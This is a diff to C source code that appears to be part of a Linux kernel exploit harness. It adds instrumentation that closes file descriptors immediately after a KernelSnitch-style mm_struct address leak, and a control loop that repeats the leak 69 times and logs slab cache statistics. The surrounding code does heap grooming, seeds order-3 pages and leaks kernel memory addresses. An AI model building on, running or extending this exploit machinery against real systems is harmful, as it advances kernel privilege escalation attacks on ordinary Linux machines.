@@ -377,6 +377,29 @@ static void mm_diag_close_progress(const char *role, size_t index, int fd,
 }
 #endif
 
+#if RMG_DIAG_CONTROLLED_MM_IMMEDIATE_CLOSE
+static size_t mm_diag_immediate_close_count;
+static size_t mm_diag_immediate_close_failures;
+
+static int controlled_mm_immediate_close(const char *role, size_t index,
+                                         int fd, int *close_errno_out) {
+  int close_result = close(fd);
+  int close_errno = close_result == 0 ? 0 : errno;
+  if (close_errno_out)
+    *close_errno_out = close_errno;
+  if (fd >= 0) {
+    mm_diag_immediate_close_count++;
+    if (close_result != 0)
+      mm_diag_immediate_close_failures++;
+  }
+#if RMG_DIAG_CONTROLLED_MM_CLOSE_TRACE
+  if (fd >= 0)
+    mm_diag_close_progress(role, index, fd, close_result, close_errno);
+#endif
+  return close_result;
+}
+#endif
+
 unsigned long controlled_mm_slab_count(void) {
   struct mm_slabinfo info = {0};
   return read_mm_slabinfo(&info) ? info.num_slabs : 0;
@@ -1669,7 +1692,12 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
                  (unsigned long long)(mm_diag_now_ms() - wait_started));
       kill(child, SIGKILL);
       while (waitpid(child, NULL, 0) < 0 && errno == EINTR) {}
+#if RMG_DIAG_CONTROLLED_MM_IMMEDIATE_CLOSE
+      controlled_mm_immediate_close("immediate-timeout", scan_attempt, fd,
+                                    NULL);
+#else
       close(fd);
+#endif
       ks->state = KERNELSNITCH_MM_NOT_FOUND;
       kernelsnitch_cleanup(ks);
       ks = NULL;
@@ -1705,7 +1733,12 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
       pr_warning("mmcollect stage=collision-failed attempt=%d pass=%d wait=%d status=%d errno=%d\n",
                  scan_attempt, pass, waited, status, errno);
 #endif
+#if RMG_DIAG_CONTROLLED_MM_IMMEDIATE_CLOSE
+      controlled_mm_immediate_close("immediate-miss", scan_attempt, fd,
+                                    NULL);
+#else
       close(fd);
+#endif
       ks->state = KERNELSNITCH_MM_NOT_FOUND;
 #if RMG_DIAG_CONTROLLED_MM_TIMING_TRACE
       stage_started_ns = controlled_mm_timing_now_ns();
@@ -1801,7 +1834,12 @@ static int controlled_leak_mm(int cpu_count, uintptr_t hint,
       return fd;
     }
 
+#if RMG_DIAG_CONTROLLED_MM_IMMEDIATE_CLOSE
+    controlled_mm_immediate_close("immediate-unmatched", scan_attempt, fd,
+                                  NULL);
+#else
     close(fd);
+#endif
     if (current_hint) {
       current_hint = 0;
       continue;
@@ -2144,8 +2182,106 @@ int collect_controlled_mm_slab_page(
       base_out, target_fds, buddy_guard_fd_out, buddy_base_out);
 }
 
+#if RMG_DIAG_CONTROLLED_MM_IMMEDIATE_CLOSE
+#ifndef RMG_DIAG_CONTROLLED_MM_CONTROL_ATTEMPTS
+#define RMG_DIAG_CONTROLLED_MM_CONTROL_ATTEMPTS 69
+#endif
+
+static int run_mm_immediate_close_control(void) {
+  int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
+  size_t attempts = 0;
+  size_t matched_fd_returns = 0;
+  int child_timed_out = 0;
+  int scan_timed_out = 0;
+  uint64_t started = mm_diag_now_ms();
+  mm_diag_immediate_close_count = 0;
+  mm_diag_immediate_close_failures = 0;
+
+  mm_diag_resource_checkpoint("mmcollect-resource-before");
+  struct mm_slabinfo slab_before = {0};
+  int slab_before_ok = read_mm_slabinfo(&slab_before);
+  rmg_diag_checkpoint("mmcollect-cache-before", slab_before.active_objs,
+                      slab_before.num_objs);
+  rmg_diag_checkpoint("mmcollect-immediate-close-start", 0,
+                      RMG_DIAG_CONTROLLED_MM_CONTROL_ATTEMPTS);
+  rmg_diag_checkpoint("mmcollect-scan-start", 0, 0);
+
+  controlled_seed_order3_pages();
+  pin_to_core(0);
+
+  for (int attempt = 1;
+       attempt <= RMG_DIAG_CONTROLLED_MM_CONTROL_ATTEMPTS; attempt++) {
+    uint64_t elapsed = mm_diag_now_ms() - started;
+    if (elapsed >= RMG_DIAG_MM_SCAN_TIMEOUT_MS) {
+      scan_timed_out = 1;
+      rmg_diag_checkpoint("mmcollect-scan-timeout", elapsed, attempt);
+      break;
+    }
+
+    uintptr_t mm = 0;
+    int fd = controlled_leak_mm(cpu_count, 0, &mm, attempt);
+    attempts = (size_t)attempt;
+    if (fd == -2) {
+      child_timed_out = 1;
+      break;
+    }
+
+    if (fd >= 0) {
+      int close_errno = 0;
+      int close_result = controlled_mm_immediate_close(
+          "immediate-match", (size_t)attempt, fd, &close_errno);
+      matched_fd_returns++;
+      char details[128];
+      snprintf(details, sizeof(details),
+               "fd=%d,close_result=%d,close_errno=%d,close_events=%zu",
+               fd, close_result, close_errno,
+               mm_diag_immediate_close_count);
+      rmg_diag_checkpoint_text("mmcollect-immediate-close", attempt,
+                               mm_diag_immediate_close_failures, details);
+    } else if (attempt == 1 || attempt % 8 == 0) {
+      rmg_diag_checkpoint("mmcollect-immediate-close-progress", attempt,
+                          mm_diag_immediate_close_count);
+    }
+  }
+
+  rmg_diag_checkpoint("mmcollect-scan-end", attempts,
+                      mm_diag_immediate_close_count);
+
+  mm_diag_resource_checkpoint("mmcollect-resource-after-close");
+  struct mm_slabinfo slab_after = {0};
+  int slab_after_ok = read_mm_slabinfo(&slab_after);
+  rmg_diag_checkpoint("mmcollect-cache-after", slab_after.active_objs,
+                      slab_after.num_objs);
+
+  char summary[160];
+  snprintf(summary, sizeof(summary),
+           "planned=%d,attempts=%zu,matched_fd_returns=%zu,close_events=%zu,"
+           "close_failures=%zu,child_timeout=%d,scan_timeout=%d,"
+           "before_ok=%d,after_ok=%d",
+           RMG_DIAG_CONTROLLED_MM_CONTROL_ATTEMPTS, attempts,
+           matched_fd_returns, mm_diag_immediate_close_count,
+           mm_diag_immediate_close_failures, child_timed_out, scan_timed_out,
+           slab_before_ok, slab_after_ok);
+  rmg_diag_checkpoint_text("mmcollect-immediate-close-done", attempts,
+                           mm_diag_immediate_close_count, summary);
+  pr_info("mmcollect immediate-close result attempts=%zu matched_fd_returns=%zu close_events=%zu close_failures=%zu child_timeout=%d scan_timeout=%d elapsed_ms=%llu\n",
+          attempts, matched_fd_returns, mm_diag_immediate_close_count,
+          mm_diag_immediate_close_failures, child_timed_out, scan_timed_out,
+          (unsigned long long)(mm_diag_now_ms() - started));
+
+  return attempts == RMG_DIAG_CONTROLLED_MM_CONTROL_ATTEMPTS &&
+                 !child_timed_out && !scan_timed_out &&
+                 !mm_diag_immediate_close_failures
+             ? 1
+             : 0;
+}
+#endif
+
 #if RMG_DIAG_CONTROLLED_MM_TRACE_ACTIVE
 int run_mm_collection_diagnostic(void) {
+#if RMG_DIAG_CONTROLLED_MM_IMMEDIATE_CLOSE
+  return run_mm_immediate_close_control();
+#endif
   const size_t batch = ORDER3_SIZE / MM_STRUCT_SZ;
   int target_fds[ORDER3_SIZE / MM_STRUCT_SZ];
   uintptr_t base = 0;
